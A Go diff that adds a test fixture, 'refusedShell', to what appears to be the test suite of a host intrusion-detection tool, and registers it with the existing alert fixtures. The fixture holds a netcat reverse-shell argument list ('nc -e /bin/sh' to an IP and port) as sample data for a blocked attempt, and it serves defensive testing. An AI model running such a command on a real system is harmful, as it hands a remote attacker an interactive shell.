@@ -74,6 +74,21 @@ func directShell() detect.Alert {
 	return a
 }
 
+// refusedShell is a program on a connection that asked for a shell and was not
+// let run it.
+func refusedShell() detect.Alert {
+	a := directShell()
+	a.Process.Comm, a.ExeName, a.Filename, a.Args = "nc", "nc.openbsd", "/usr/bin/nc.openbsd", []string{"nc", "-e", "/bin/sh", "10.0.0.9", "4444"}
+	a.Lineage[0] = detect.Ancestor{Key: key(42), Comm: "nc", ExePath: "/usr/bin/nc.openbsd"}
+	a.Trigger, a.Refusals = domain.KindRefused, 1
+	a.Refused = &domain.Refused{
+		Process: a.Process,
+		File:    domain.FileID{Dev: 8, Ino: 700}, FileSize: 125_000, FileOwner: 0, FileGroup: 0, FileMode: 0o100755,
+		Filename: "/bin/sh", Name: "dash", Asker: "nc.openbsd", ByFile: true,
+	}
+	return a
+}
+
 // relayedShell is a shell between pipes whose other ends a process takes to the
 // network.
 func relayedShell() detect.Alert {
@@ -163,7 +178,7 @@ func truncated() detect.Alert {
 func everyRule() []detect.Alert {
 	return []detect.Alert{
 		directShell(), relayedShell(), unearnedPrivilege(), tamperedCredentials(), foreignCode(), untrustedProgram(),
-		unexpectedHelper(),
+		unexpectedHelper(), refusedShell(),
 	}
 }
 
